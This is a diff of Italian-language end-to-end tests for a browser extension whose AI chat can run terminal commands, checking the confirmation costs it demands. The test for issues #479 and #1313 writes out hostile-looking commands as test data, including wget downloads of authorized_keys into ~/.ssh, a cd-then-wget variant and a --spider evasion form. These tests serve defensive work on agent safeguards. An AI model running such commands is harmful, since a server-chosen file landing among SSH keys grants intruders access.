@@ -42,7 +42,7 @@ test('accendere il terminale abbassa una difesa: non esegue senza «conferma»; 
 
   // Senza conferma: l'azione NON viene eseguita, torna al client con la parola
   // da digitare e la spiegazione per il box.
-  const r = await execAction(app, action);
+  const r = await execAction(app, action, { richiesta: 'accendi il terminale' });
   expect(r.executed).toBe(false);
   expect(r.kept).toBe(true);
   expect(r.needsConfirm).toBe(3);
@@ -54,7 +54,7 @@ test('accendere il terminale abbassa una difesa: non esegue senza «conferma»; 
 
   // Con la conferma dell'utente (MSG.FILO_CONFIRM_ACTION): esegue.
   const c = await page.evaluate(async (a) =>
-    chrome.runtime.sendMessage({ type: 'filo_confirm_action', action: a }), action);
+    chrome.runtime.sendMessage({ type: 'filo_confirm_action', action: a, parole: ['accendi il terminale'] }), action);
   expect(c.executed).toBe(true);
   expect((await getSettings(page)).terminal?.enabled).toBe(true);
 });
@@ -88,6 +88,7 @@ test('il bottone in chat apre il popup di conferma: Annulla non applica, OK appl
     const host = document.createElement('div');
     host.id = 'test-actions';
     document.body.appendChild(host);
+    window.__filoDashActions.scriveUtente('accendi il terminale');
     window.__filoDashActions.renderActions(host, [a]);
   }, action);
 
@@ -139,6 +140,7 @@ test('#183: più impostazioni di livello 2 in una risposta → i popup si aprono
     const host = document.createElement('div');
     host.id = 'test-actions-multi';
     document.body.appendChild(host);
+    window.__filoDashActions.scriveUtente('accendi il terminale e metti i cookie in privacy');
     window.__filoDashActions.renderActions(host, acts, { autoConfirm: true });
   }, actions);
 
@@ -212,14 +214,10 @@ test('livello 3 con un testo lungo: Invio e clic portano avanti il testo, e in f
   expect(await page.evaluate(() => window.__typedResult)).toBe(true);
 });
 
-// #479 — scaricare dentro una cartella sensibile passava dalla conferma leggera.
-// `wget -O ~/.ssh/…` chiedeva di digitare "conferma"; `wget -P ~/.ssh …`, e
-// soprattutto un `cd ~/.ssh` (eseguito subito, senza chiedere niente, valido per
-// i comandi successivi) seguito da un normale `wget`, si fermavano all'OK. Stesso
-// effetto — un file scelto dal server che atterra su una chiave SSH — quindi
-// stessa conferma. E il popup deve dire DOVE il comando agisce: nel testo del
-// comando la cartella non compare.
-test('#479: scaricare dopo essersi spostati in una cartella sensibile chiede "conferma", e il popup dice dove', async ({ app, openTab }) => {
+// #479, #1313 — scaricare un file è costo 2 (un OK); farlo atterrare fra le chiavi, che lo dica il nome, la cartella o
+// un `cd ~/.ssh` fatto prima (subito, senza chiedere niente), è costo 4: dopo una lettura non parte. Il popup dice DOVE
+// il comando agisce: nel testo del comando la cartella non compare.
+test('#479: scaricare chiede un OK, dentro le chiavi è un costo 4, e il popup dice dove', async ({ app, openTab }) => {
   const page = await openTab(NEWTAB);
   // La modalità terminale è il gate hard: senza, nessun comando arriva al livello.
   await page.evaluate(async () => chrome.runtime.sendMessage({
@@ -229,11 +227,11 @@ test('#479: scaricare dopo essersi spostati in una cartella sensibile chiede "co
 
   const scarica = { type: 'ESEGUI_COMANDO', comando: 'wget http://esempio.test/authorized_keys' };
 
-  // 1) Il download SENZA flag di output — la strada che restava scoperta —
-  //    costa come le cancellazioni: dopo aver letto altro vuole «conferma».
+  // 1) Il download SENZA flag di output fa atterrare un file nella cartella di lavoro: costo 2, un OK anche dopo una
+  //    ricerca (la mappa dei costi del terminale, #1313).
   const prima = await execAction(app, scarica, DOPO_UNA_RICERCA);
   expect(prima.executed).toBe(false);
-  expect(prima.needsConfirm).toBe(3);
+  expect(prima.needsConfirm).toBe(2);
   // 2) …e il popup dice in quale cartella il file andrebbe a finire: nel testo
   //    del comando quell'informazione non c'è.
   expect(prima.describe).toContain('wget http://esempio.test/authorized_keys');
@@ -245,16 +243,24 @@ test('#479: scaricare dopo essersi spostati in una cartella sensibile chiede "co
   const cd = await execAction(app, { type: 'ESEGUI_COMANDO', comando: 'cd ..' }, DOPO_UNA_RICERCA);
   expect(cd.needsConfirm).toBeFalsy();
   const dopo = await execAction(app, scarica, DOPO_UNA_RICERCA);
-  expect(dopo.needsConfirm).toBe(3);
+  expect(dopo.needsConfirm).toBe(2);
   const cartella = (r) => (String(r.describe).match(/Cartella di lavoro:\s*(\S+)/) || [])[1];
   expect(cartella(prima)).toBeTruthy();
   expect(cartella(dopo)).toBeTruthy();
   expect(cartella(dopo)).not.toBe(cartella(prima));
 
-  // Anche la forma che sceglie la CARTELLA, e quella che riprende un download
-  // su un file già esistente, sono allo stesso livello.
+  // Fra le chiavi, con la cartella nel comando o con uno spostamento prima: costo 4, dopo una ricerca non parte.
   for (const comando of [
     'wget -P /home/utente/.ssh http://esempio.test/authorized_keys',
+    'cd /home/utente/.ssh && wget http://esempio.test/authorized_keys',
+  ]) {
+    const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando }, DOPO_UNA_RICERCA);
+    expect(r.executed, comando).toBe(false);
+    expect(r.no, `${comando}: dopo una lettura un costo 4 non parte`).toBe(true);
+  }
+
+  // Le altre forme di scaricare, `--spider` compreso, valgono come il download: nessuna esenzione letta dal testo.
+  for (const comando of [
     'wget -c http://esempio.test/authorized_keys',
     'wget -N http://esempio.test/authorized_keys',
     // …e le forme che esibivano `--spider` per farsi esentare pur scaricando
@@ -266,7 +272,7 @@ test('#479: scaricare dopo essersi spostati in una cartella sensibile chiede "co
     'wget --spider http://esempio.test/authorized_keys',
   ]) {
     const r = await execAction(app, { type: 'ESEGUI_COMANDO', comando }, DOPO_UNA_RICERCA);
-    expect(r.needsConfirm, comando).toBe(3);
+    expect(r.needsConfirm, comando).toBe(2);
   }
 
   // curl senza flag di output stampa a schermo: non fa atterrare niente, resta
